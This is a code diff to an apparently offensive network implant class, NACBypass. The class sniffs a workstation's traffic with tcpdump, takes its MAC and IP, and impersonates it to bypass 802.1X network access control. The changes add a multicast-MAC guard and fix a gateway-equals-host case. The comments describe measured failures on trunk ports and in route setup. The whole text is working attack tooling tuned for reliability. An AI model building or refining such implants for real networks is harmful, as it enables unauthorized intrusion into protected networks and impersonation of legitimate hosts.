@@ -143,6 +143,35 @@ def _lease_fields(path: str):
     return address, prefix, router
 
 
+def _is_group_mac(mac: str) -> bool:
+    """Whether `mac` has the group bit set, so nobody's unicast address.
+
+    **A next hop is never a group address**, and
+    `_discover_from_a_syn`'s guard refused only the broadcast address,
+    this implant and the sender. Measured through the real reader:
+    `02:aa:bb:cc:dd:01 > 33:33:00:00:00:16` and `> 01:00:5e:00:00:fb`
+    both came back as the host's next hop.
+
+    Reachable without forging anything. libpcap computes `tcp[13]` from
+    a fixed offset, so on a trunk port an 802.1Q tag shifts every
+    header four bytes and the filter can match frames that are not TCP
+    at all -- a multicast listener report, a neighbour solicitation --
+    whose destination is exactly this. Observed in a container on a
+    tagged interface.
+
+    What it cost: the ARP arm then accepts no other source as the
+    gateway, no ARP frame has a multicast sender, so the static pair is
+    silently dropped and `configure_network` falls to DHCP -- which
+    takes a **second** address under the host's MAC on an 802.1X port
+    rather than sharing the one it already has.
+    """
+    first = (mac or "").split(":")[0]
+    try:
+        return bool(int(first, 16) & 1)
+    except ValueError:
+        return False
+
+
 def _covering_prefix(first: str, second: str) -> Optional[int]:
     """The longest prefix length that holds both addresses, or None.
 
@@ -790,6 +819,17 @@ class NACBypass:
         and not an observed next hop, and `configure_network` refuses a
         netmask derived from an address off the segment.
         """
+        # **`tcp[13]` is a fixed offset, so this filter is for an
+        # access port.** libpcap computes it from the start of the
+        # frame, and an 802.1Q tag shifts every header four bytes -- so
+        # on a trunk port a tagged SYN does not match and frames that
+        # are not TCP sometimes do. Left as it is, deliberately: the
+        # failure direction is safe, because no victim MAC means
+        # `discover_hosts` refuses and the irreversible rung is never
+        # offered, and the port this rung taps is the one a workstation
+        # is on, which is an access port. What a mismatched frame can
+        # do is covered by the group-address guard below and by the ARP
+        # arm, which accepts only a unicast next hop.
         r = _run(
             f"timeout {min(self.discovery_timeout, 30)} "
             f"tcpdump -i {self.downstream} -c 1 -e -nn 'tcp[13] & 2 != 0'",
@@ -806,8 +846,9 @@ class NACBypass:
             if source in ("ff:ff:ff:ff:ff:ff", self.implant_mac):
                 continue
             victim = source
-            if destination not in ("ff:ff:ff:ff:ff:ff", self.implant_mac,
-                                   source):
+            if (destination not in ("ff:ff:ff:ff:ff:ff", self.implant_mac,
+                                    source)
+                    and not _is_group_mac(destination)):
                 next_hop = destination
             break
         if victim is None:
@@ -1443,7 +1484,31 @@ class NACBypass:
             # real mask and a real router to read instead of a derived
             # one.
             covering = _covering_prefix(self.victim_ip, self.gateway_ip)
-            if covering is not None and covering < _NAC_WIDEST_SEGMENT:
+            if covering is None:
+                # **The two addresses are the same one.** `victim_ip`
+                # and `gateway_ip` both come from `_discover_via_arp`,
+                # which validates each with `_is_ipv4` and refuses
+                # `0.0.0.0`, so this is the only cause left -- a second
+                # MAC claiming the host's address, which is a forged
+                # frame or a duplicate-address conflict.
+                #
+                # It used to fall through to `/24` and
+                # `ip route replace default via <the bridge's own
+                # address>`, which the kernel **accepts**: measured,
+                # exit 0, `default via 10.0.0.1 dev br0` with
+                # `10.0.0.1/24` on br0, and `ip route get 8.8.8.8`
+                # answering `dev br0 src 10.0.0.1`. A default route to
+                # itself. `_route_taken` set, `configure_network`
+                # answering True, the rung recorded as a take, and not
+                # one packet able to leave -- the same shape as the
+                # too-wide derivation below, at a different input.
+                logger.error(
+                    "nac_bypass: the address ARP offered as the gateway is "
+                    "%s, which is the host's own address -- a forged frame "
+                    "or a duplicate-address conflict, and a default route "
+                    "to this bridge itself. Asking DHCP as %s instead",
+                    self.gateway_ip, self.victim_mac)
+            elif covering < _NAC_WIDEST_SEGMENT:
                 logger.error(
                     "nac_bypass: %s and the address ARP offered as the "
                     "gateway, %s, share only a /%d -- wider than any one "
@@ -1453,7 +1518,7 @@ class NACBypass:
                     self.victim_ip, self.gateway_ip, covering,
                     self.victim_mac)
             else:
-                bits = 24 if covering is None or covering >= 24 else covering
+                bits = 24 if covering >= 24 else covering
                 address = "%s/%d" % (self.victim_ip, bits)
                 gateway = self.gateway_ip
                 logger.info("Static IP %s gw %s on %s",
